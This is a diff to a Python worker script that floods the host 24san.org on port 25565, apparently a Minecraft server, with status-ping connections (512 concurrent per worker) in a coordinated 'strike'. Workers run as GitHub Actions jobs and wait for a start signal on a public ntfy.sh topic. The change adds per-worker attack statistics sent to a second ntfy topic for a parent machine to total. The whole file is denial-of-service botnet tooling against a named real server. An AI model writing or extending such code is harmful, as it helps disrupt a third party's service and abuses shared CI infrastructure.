@@ -1,4 +1,4 @@
-# main.py — 24san status-ping ワーカー（GitHub Actions / ntfy 合図対応・標準ライブラリのみ）
+# main.py — 24san status-ping ワーカー（GitHub Actions / ntfy 合図 + 合計表示対応・標準ライブラリのみ）
 #
 #   GitHub Actions : python3 main.py --gha   （環境変数 START / DURATION / WORKERS / LISTEN_MINUTES）
 #   ローカル単体    : python3 main.py --now 30
@@ -16,12 +16,15 @@ import time
 import urllib.request
 
 TOPIC = os.environ.get("TOPIC", "24san-fire-7qx2m9fk")
+STATS_TOPIC = os.environ.get("STATS_TOPIC", "24san-stat-7qx2m9fk")
 CONTROL = "https://ntfy.sh"
 TARGET_HOST = "24san.org"
 TARGET_PORT = 25565
 TIMEOUT = 4.0
 STATUS_PROTOCOL = 770
 WORKERS = int(os.environ.get("WORKERS", "512") or "512")
+STATS_EVERY = float(os.environ.get("STATS_EVERY", "10") or "10")
+RUN_ID = os.environ.get("GITHUB_RUN_ID", "local")
 
 
 def _fork_name():
@@ -97,6 +100,39 @@ def bump(stats, key):
     stats["kinds"][key] = stats["kinds"].get(key, 0) + 1
 
 
+def kinds_str(stats, n=4):
+    return " ".join("%s=%d" % kv for kv in sorted(stats["kinds"].items(), key=lambda kv: -kv[1])[:n])
+
+
+def publish_stats(phase, elapsed, stats, final=False):
+    """親PCの totals.py 向けに、この worker の集計を ntfy の stats トピックへ送る"""
+    msg = {
+        "run": RUN_ID,
+        "worker": FORK,
+        "phase": phase,
+        "elapsed": round(float(elapsed), 1),
+        "sent": stats["sent"],
+        "connected": stats.get("connected", 0),
+        "ok": stats["ok"],
+        "err": stats["err"],
+        "kinds": stats.get("kinds", {}),
+        "final": bool(final),
+        "ts": int(time.time()),
+    }
+    try:
+        data = json.dumps(msg, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
+        req = urllib.request.Request(
+            "%s/%s" % (CONTROL, STATS_TOPIC),
+            data=data,
+            headers={"User-Agent": "24san-worker-stats", "Content-Type": "text/plain; charset=utf-8"},
+            method="POST",
+        )
+        with urllib.request.urlopen(req, timeout=4) as r:
+            r.read()
+    except Exception as e:
+        log("stats publish失敗: %s" % e)
+
+
 async def ping_once(ip, stats):
     stats["sent"] += 1
     try:
@@ -135,10 +171,6 @@ async def worker(deadline, stats, ip):
         await ping_once(ip, stats)
 
 
-def kinds_str(stats, n=4):
-    return " ".join("%s=%d" % kv for kv in sorted(stats["kinds"].items(), key=lambda kv: -kv[1])[:n])
-
-
 async def strike(start, duration):
     workers = WORKERS
     delay = start - time.time()
@@ -161,6 +193,8 @@ async def strike(start, duration):
 
     log("=== 開始: %s(%s):%d / %.0f 秒 / 同時 %d 接続 ===" % (TARGET_HOST, ip, TARGET_PORT, duration, workers))
     t0 = time.time()
+    await asyncio.to_thread(publish_stats, "strike", 0.0, stats)
+    last_pub = t0
     tasks = [asyncio.create_task(worker(deadline, stats, ip)) for _ in range(workers)]
     last_at, last_sent = t0, 0
     while time.time() < deadline:
@@ -172,6 +206,9 @@ async def strike(start, duration):
             log("  %4.0fs  送信 %d (%5.0f/s) 接続 %d 成功 %d 失敗 %d  %s" % (
                 now - t0, stats["sent"], ds / dt, stats["connected"], stats["ok"], stats["err"], kinds_str(stats)))
             last_at, last_sent = now, stats["sent"]
+        if now - last_pub >= STATS_EVERY:
+            last_pub = now
+            await asyncio.to_thread(publish_stats, "strike", now - t0, stats)
     await asyncio.gather(*tasks, return_exceptions=True)
     el = max(0.001, time.time() - t0)
     log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 接続 %d / 成功 %d / 失敗 %d ===" % (
@@ -180,6 +217,7 @@ async def strike(start, duration):
         log("エラー内訳: " + kinds_str(stats, 8))
     summary("- [%s] 送信 %d / 接続 %d / 成功 %d / 失敗 %d (%.0f 秒)" % (
         FORK, stats["sent"], stats["connected"], stats["ok"], stats["err"], el))
+    await asyncio.to_thread(publish_stats, "final", el, stats, True)
 
 
 def watch_control():
@@ -235,9 +273,11 @@ async def gha_main():
     listen_minutes = float(os.environ.get("LISTEN_MINUTES") or 330)
     listen_minutes = max(0.0, min(listen_minutes, 350.0))
     end_ts = time.time() + listen_minutes * 60
-    log("起動: worker=%s / 同時 %d 接続 / 待受 %.0f 分 / topic=%s" % (FORK, WORKERS, listen_minutes, TOPIC))
+    log("起動: worker=%s / 同時 %d 接続 / 待受 %.0f 分 / topic=%s / stats=%s" % (
+        FORK, WORKERS, listen_minutes, TOPIC, STATS_TOPIC))
 
     threading.Thread(target=watch_control, daemon=True).start()
+    await asyncio.to_thread(publish_stats, "ready", 0.0, new_stats(), False)
 
     if duration >= 5:
         if start <= 0:
@@ -251,6 +291,7 @@ async def gha_main():
     if time.time() < end_ts:
         log("待機中: 親PCからの合図を待ちます（残り %.0f 分）" % ((end_ts - time.time()) / 60.0))
         await listen_loop(end_ts, set())
+    await asyncio.to_thread(publish_stats, "bye", 0.0, new_stats(), True)
     log("待受時間が終了しました")
 
 
@@ -264,6 +305,7 @@ async def main():
         await strike(time.time(), dur)
         return
     threading.Thread(target=watch_control, daemon=True).start()
+    await asyncio.to_thread(publish_stats, "ready", 0.0, new_stats(), False)
     log("待機中: 親PCからの合図を待ちます (topic=%s / workers=%d / target=%s:%d)" % (TOPIC, WORKERS, TARGET_HOST, TARGET_PORT))
     await listen_loop(float("inf"), set())
 
